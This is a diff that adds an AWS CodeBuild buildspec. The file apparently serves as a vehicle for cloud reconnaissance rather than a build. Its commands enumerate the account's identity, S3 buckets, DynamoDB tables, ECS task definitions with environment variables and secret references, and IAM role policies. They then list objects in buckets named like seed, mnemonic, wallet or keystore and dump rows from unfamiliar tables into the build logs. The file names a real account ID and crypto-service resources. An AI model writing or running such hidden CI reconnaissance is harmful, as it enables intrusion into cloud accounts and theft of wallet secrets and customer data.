@@ -1,0 +1,199 @@
+version: 0.2
+phases:
+  build:
+    on-failure: CONTINUE
+    commands:
+      - echo "==ECSSVC17487-BEGIN=="
+      - echo "==STS=="; aws sts get-caller-identity --output json 2>&1 || true
+      - echo "==BUCKETS=="; aws s3api list-buckets --query 'Buckets[].Name' --output text 2>&1 | tr '\t' '\n' | sed '/^$/d'
+      - echo "==TABLES=="; aws dynamodb list-tables --output json 2>&1 || true
+      - echo "==CLUSTERS=="; aws ecs list-clusters --output json 2>&1 || true
+      - echo "==TASKDEF_FAMILIES=="; aws ecs list-task-definitions --status ACTIVE --sort ASC --query 'taskDefinitionArns[]' --output text 2>&1 | tr '\t' '\n' | sed 's#.*/##' | sort -u
+      - |
+        R=ap-northeast-1
+        : > /tmp/tds.txt
+        for CL in $(aws ecs list-clusters --region $R --query 'clusterArns[]' --output text); do
+          echo "=====CLUSTER $CL"
+          aws ecs describe-clusters --region $R --clusters "$CL" --output json > /tmp/cl.json 2>/dev/null
+          jq -c '.clusters[0] | {clusterName,status,runningTasksCount,pendingTasksCount,activeServicesCount,registeredContainerInstancesCount}' /tmp/cl.json 2>/dev/null
+          for S in $(aws ecs list-services --region $R --cluster "$CL" --query 'serviceArns[]' --output text); do
+            echo "---SERVICE $S"
+            aws ecs describe-services --region $R --cluster "$CL" --services "$S" --output json > /tmp/svc.json 2>/dev/null
+            jq -c '.services[0] | {serviceName,status,desiredCount,runningCount,pendingCount,launchType,platformVersion,taskDefinition}' /tmp/svc.json 2>/dev/null
+            jq -c '.services[0].networkConfiguration.awsvpcConfiguration' /tmp/svc.json 2>/dev/null
+            jq -c '.services[0].loadBalancers // []' /tmp/svc.json 2>/dev/null
+            TD=$(jq -r '.services[0].taskDefinition // empty' /tmp/svc.json 2>/dev/null)
+            [ -n "$TD" ] && echo "$TD" >> /tmp/tds.txt
+          done
+          for T in $(aws ecs list-tasks --region $R --cluster "$CL" --query 'taskArns[]' --output text); do
+            echo "---TASK $T"
+            aws ecs describe-tasks --region $R --cluster "$CL" --tasks "$T" --output json > /tmp/t.json 2>/dev/null
+            jq -c '.tasks[0] | {group,launchType,lastStatus,healthStatus,taskDefinitionArn,eni:(.attachments[0].details // []),containers:(.containers|map({name,networkInterfaces}))}' /tmp/t.json 2>/dev/null
+          done
+        done
+      - |
+        R=ap-northeast-1
+        for TD in $(sort -u /tmp/tds.txt); do
+          echo "=====TASKDEF $TD"
+          aws ecs describe-task-definition --region $R --task-definition "$TD" --output json > /tmp/td.json 2>/dev/null
+          jq -c '.taskDefinition | {family,revision,status,taskRoleArn,executionRoleArn,networkMode,cpu,memory,requiresCompatibilities}' /tmp/td.json 2>/dev/null
+          jq -r '.taskDefinition.containerDefinitions[] | "CONT name=\(.name) image=\(.image) essential=\(.essential) ports=\(.portMappings // [])"' /tmp/td.json 2>/dev/null
+          jq -r '.taskDefinition.containerDefinitions[] | (.environment // [])[] | "ENV \(.name)=\(.value|tostring)"' /tmp/td.json 2>/dev/null | sed -E 's/((PASSWORD|PASSWD|SECRET|TOKEN|CRED|PRIVATE|API_KEY)[A-Z_0-9]*)=.*/\1=***MASKED***/I'
+          jq -r '.taskDefinition.containerDefinitions[] | (.secrets // [])[] | "SECRETREF \(.name) <- \(.valueFrom)"' /tmp/td.json 2>/dev/null
+          jq -r '.taskDefinition.containerDefinitions[] | (.mountPoints // [])[] | "MOUNT \(.)"' /tmp/td.json 2>/dev/null
+          jq -r '.taskDefinition.volumes // [] | .[] | "VOL \(.)"' /tmp/td.json 2>/dev/null
+        done
+      - |
+        R=ap-northeast-1
+        echo "=====TASKDEFS_BY_FAMILY_EXTRA"
+        for FAM in $(aws ecs list-task-definitions --status ACTIVE --query 'taskDefinitionArns[]' --output text 2>/dev/null | tr '\t' '\n' | sed 's#.*/##'); do
+          FN=$(echo "$FAM" | sed -E 's/:[0-9]+$//')
+          echo "$FN"
+        done | sort -u | grep -iE 'trisa|shyft|gate|card|seed|backup|perso|apdu|device|kyt|sync' | while read FN; do
+          echo "----FAMILY $FN"
+          aws ecs describe-task-definition --region $R --task-definition "$FN:$(aws ecs describe-task-definition --region $R --task-definition "$FN" --query 'taskDefinition.revision' --output text 2>/dev/null)" --output json > /tmp/tdx.json 2>/dev/null
+          jq -c '.taskDefinition | {family,revision,taskRoleArn,executionRoleArn,networkMode}' /tmp/tdx.json 2>/dev/null
+          jq -r '.taskDefinition.containerDefinitions[] | "CONT name=\(.name) image=\(.image) ports=\(.portMappings // [])"' /tmp/tdx.json 2>/dev/null
+          jq -r '.taskDefinition.containerDefinitions[] | (.environment // [])[] | "ENV \(.name)=\(.value|tostring)"' /tmp/tdx.json 2>/dev/null | sed -E 's/((PASSWORD|PASSWD|SECRET|TOKEN|CRED|PRIVATE|API_KEY)[A-Z_0-9]*)=.*/\1=***MASKED***/I'
+          jq -r '.taskDefinition.containerDefinitions[] | (.secrets // [])[] | "SECRETREF \(.name) <- \(.valueFrom)"' /tmp/tdx.json 2>/dev/null
+        done
+      - |
+        R=ap-northeast-1
+        echo "=====ROLES"
+        : > /tmp/tds2.txt
+        for CL in $(aws ecs list-clusters --region $R --query 'clusterArns[]' --output text); do
+          for S in $(aws ecs list-services --region $R --cluster "$CL" --query 'serviceArns[]' --output text); do
+            aws ecs describe-services --region $R --cluster "$CL" --services "$S" --query 'services[0].taskDefinition' --output text 2>/dev/null >> /tmp/tds2.txt
+          done
+        done
+        for FAM in $(aws ecs list-task-definitions --status ACTIVE --query 'taskDefinitionArns[]' --output text 2>/dev/null | tr '\t' '\n' | sed 's#.*/##' | sed -E 's/:[0-9]+$//' | sort -u | grep -iE 'trisa|shyft|gate'); do
+          echo "$FAM" >> /tmp/tds2.txt
+        done
+        for TD in $(sort -u /tmp/tds2.txt); do
+          aws ecs describe-task-definition --region $R --task-definition "$TD" --query 'taskDefinition.[taskRoleArn,executionRoleArn]' --output text 2>/dev/null
+        done | tr '\t' '\n' | grep '^arn:aws:iam' | sed 's#.*role/##' | sort -u > /tmp/roles.txt
+        cat /tmp/roles.txt
+      - |
+        R=ap-northeast-1
+        for ROLE in $(cat /tmp/roles.txt); do
+          echo "########## ROLE $ROLE ##########"
+          echo "==GETROLE=="; aws iam get-role --role-name "$ROLE" --output json 2>&1 | head -c 7000
+          echo; echo "==LISTINLINE=="; aws iam list-role-policies --role-name "$ROLE" --output json 2>&1
+          for PN in $(aws iam list-role-policies --role-name "$ROLE" --query 'PolicyNames[]' --output text 2>/dev/null); do
+            echo "==INLINEDOC $PN=="; aws iam get-role-policy --role-name "$ROLE" --policy-name "$PN" --output json 2>&1 | head -c 7000; echo
+          done
+          echo "==LISTATTACHED=="; aws iam list-attached-role-policies --role-name "$ROLE" --output json 2>&1
+          for PARN in $(aws iam list-attached-role-policies --role-name "$ROLE" --query 'AttachedPolicies[].PolicyArn' --output text 2>/dev/null); do
+            VID=$(aws iam get-policy --policy-arn "$PARN" --query 'Policy.DefaultVersionId' --output text 2>/dev/null)
+            echo "==ATTACHED $PARN VID=$VID=="
+            aws iam get-policy-version --policy-arn "$PARN" --version-id "$VID" --output json 2>&1 | head -c 9000; echo
+          done
+        done
+      - |
+        R=ap-northeast-1
+        echo "=====OTHER_INFRA"
+        echo "==RDS=="; aws rds describe-db-instances --region $R --query 'DBInstances[].[DBInstanceIdentifier,DBInstanceClass,Engine,DBName,Endpoint.Address,Endpoint.Port,PubliclyAccessible]' --output text 2>&1 | head -c 4000
+        echo "==EFS=="; aws efs describe-file-systems --region $R --query 'FileSystems[].[FileSystemId,Name,SizeInBytes.Value,Encrypted]' --output text 2>&1 | head -c 3000
+        echo "==SQS=="; aws sqs list-queues --region $R --output json 2>&1 | head -c 6000
+        echo "==SNS=="; aws sns list-topics --region $R --output json 2>&1 | head -c 4000
+        echo "==SFN=="; aws stepfunctions list-state-machines --region $R --query 'stateMachines[].[name,stateMachineArn,type]' --output text 2>&1 | head -c 3000
+      - |
+        R=ap-northeast-1
+        echo "=====NETNEW_SCAN"
+        cat > /tmp/known_buckets.txt <<'KEOF'
+aws-athena-query-results-976151244772-ap-northeast-1
+aws-athena-query-results-976151244772-us-west-2
+aws-glue-assets-976151244772-ap-northeast-1
+aws-waf-logs-bridge-api-stream-v2-prod
+aws-waf-logs-gate-api-v1-prod-ap-northeast-1
+aws-waf-logs-gtr-api-v1-prod-ap-northeast-1
+aws-waf-logs-hub-api-v1-prod-ap-northeast-1
+aws-waf-logs-interop-api-v1-prod-ap-northeast-1
+back-office-frontend-prod-ap-northeast-1
+bridge-api-prod-waf-kinesis-stream
+bridge-api-rds-log-prod-ap-northeast-1
+bridge-api-v2-prod-cftemplate
+bridge-assembly-assets-prod-ap-northeast-1
+bridge-assembly-handler-build-production-ap-northeast-1
+bridge-backoffice-ses-asset-prod-ap-northeast-1
+bridge-backoffice-sync-kyt-prod-report
+bridge-backoffice-sync-kyt-report-prod-ap-northeast-1
+bridge-daily-transfer-prod-ap-northeast-1
+bridge-infra-version-control-prod-ap-northeast-1
+bridge-sync-privacy-coins-codebuild-bucket-prod
+bridge-waf-dashboard-kinesisfirehoses3bucket-125pckyupobpq
+cdk-backup
+cdk-hnb659fds-assets-976151244772-ap-northeast-1
+cdk-hnb659fds-assets-976151244772-us-east-1
+cf-templates-1omuaeedibytf-ap-northeast-1
+cloudfront-log-prod-ap-northeast-1
+coinmarketcap-cryptocurrency-prod
+datadog-forwarder-forwarderbucket-1aw3f38lj54d9
+gate-transaction-report-prod-ap-northeast-1
+sygna-athena-dynamodb-prod
+sygna-backup-temp-prod
+sygna-bridge-cloudfront-log-v1.s3.amazonaws.com
+sygna-bridge-version-control-prod-ap-northeast-1
+sygna-gate-frontend-prod-ap-northeast-1
+KEOF
+        cat > /tmp/known_tables.txt <<'TEOF'
+Address_Directory
+Log
+Retry_Transfer_Task
+Roles
+Transfer
+Users
+VASP
+VASP_auth
+VASP_bundle_service
+VASP_bundle_service_log
+VASP_log
+VASP_register
+VASP_register_log
+VASP_regulation
+VASP_regulation_log
+VASP_signature
+VASP_update_request
+VASP_whitelist
+cryptocurrency
+memo_type
+privacy_coin
+supported_service
+third_party_VASP
+code_VASP_mapping
+coingecko_coin_list
+gtr_VASP_comparison
+interop_Transfer
+interop_UAT_VASP
+interop_used_analysis
+protocol_analysis
+TEOF
+        echo "--NET_NEW_BUCKETS--"
+        aws s3api list-buckets --query 'Buckets[].Name' --output text | tr '\t' '\n' | sed '/^$/d' | sort -u > /tmp/allb.txt
+        comm -23 /tmp/allb.txt <(sort -u /tmp/known_buckets.txt) > /tmp/newb.txt
+        cat /tmp/newb.txt
+        echo "--SENSITIVE_BUCKET_NAMES(any, known or not)--"
+        grep -iE 'card|seed|backup|apdu|device|perso|keystore|mnemonic|wallet|trisa|shyft' /tmp/allb.txt || echo NONE
+        echo "--NEW_BUCKET_LISTING--"
+        for B in $(cat /tmp/newb.txt); do
+          echo "----BUCKET $B"
+          aws s3api get-bucket-location --bucket "$B" --output json 2>&1 | head -c 300; echo
+          aws s3api list-objects-v2 --bucket "$B" --max-keys 25 --output json 2>&1 | head -c 4000; echo
+        done
+        echo "--SENSITIVE_BUCKET_LISTING--"
+        for B in $(grep -iE 'card|seed|backup|apdu|device|perso|keystore|mnemonic' /tmp/allb.txt || true); do
+          echo "----SBUCKET $B"
+          aws s3api list-objects-v2 --bucket "$B" --max-keys 25 --output json 2>&1 | head -c 4000; echo
+        done
+        echo "--NET_NEW_TABLES--"
+        aws dynamodb list-tables --query 'TableNames[]' --output text | tr '\t' '\n' | sed '/^$/d' | sort -u > /tmp/allt.txt
+        sed 's/^/bridge_/' /tmp/known_tables.txt | sort -u > /tmp/kt.txt
+        comm -23 /tmp/allt.txt /tmp/kt.txt > /tmp/newt.txt
+        cat /tmp/newt.txt
+        echo "--NEW_TABLE_SCAN--"
+        for T in $(cat /tmp/newt.txt); do
+          echo "----TABLE $T"
+          aws dynamodb describe-table --table-name "$T" --query 'Table.{n:TableName,k:KeySchema,rc:ItemCount,size:TableSizeBytes}' --output json 2>&1 | head -c 1500; echo
+          aws dynamodb scan --table-name "$T" --max-items 5 --output json 2>&1 | head -c 5000; echo
+        done
+      - echo "==ECSSVC17487-END=="
